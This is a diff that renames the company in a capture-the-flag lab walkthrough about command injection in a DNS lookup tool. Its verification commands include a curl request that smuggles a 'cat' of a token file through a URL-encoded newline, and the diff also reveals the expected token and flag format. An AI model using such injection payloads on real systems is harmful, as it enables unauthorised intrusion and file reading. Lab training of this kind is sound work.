@@ -1,4 +1,4 @@
-# TrueNorth Hosting - Filtered Injection
+# Trailline - Filtered Injection
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `web-2-5-filtered-injection/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **TrueNorth Hosting - Filtered Injection** in the platform
+- [ ] Launched **Trailline - Filtered Injection** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **45 minutes** · Difficulty: **intermediate**
@@ -21,7 +21,7 @@
 
 ## Scenario
 
-TrueNorth Hosting provides managed DNS and hosting services for small businesses.
+Trailline provides managed DNS and hosting services for small businesses.
 Their customer portal includes a DNS lookup tool that lets users check domain
 records directly from the browser.
 
@@ -71,7 +71,7 @@ These are the lab's verification commands, with the target replaced by
 **Web application responds**
 
 ```bash
-curl -s http://<target>/ | grep -ci 'truenorth' | awk '{print ($1>=1)?"ok":"none"}'
+curl -s http://<target>/ | grep -ci 'trailline' | awk '{print ($1>=1)?"ok":"none"}'
 ```
 
 Expected: `ok`
@@ -95,7 +95,7 @@ Expected: `1`
 **Extract token 1 via newline injection**
 
 ```bash
-curl -s -d 'domain=example.com%0acat /opt/truenorth/hidden_config/token1.txt' http://<target>/lookup | grep -oE 'f1lt3r_byp4ss' | head -1
+curl -s -d 'domain=example.com%0acat /opt/trailline/hidden_config/token1.txt' http://<target>/lookup | grep -oE 'f1lt3r_byp4ss' | head -1
 ```
 
 Expected: `f1lt3r_byp4ss`
@@ -139,7 +139,7 @@ If you see uid output, the injection works. Now explore the filesystem.
 
 <details><summary>Hint 3 (unlocks after 35 minutes)</summary>
 
-Use newline injection to list directories. Look under /opt/truenorth/
+Use newline injection to list directories. Look under /opt/trailline/
 for a hidden configuration directory containing the first token. The
 second token is in a common flag location. Assemble them in the format
 OCR{token1_token2}.
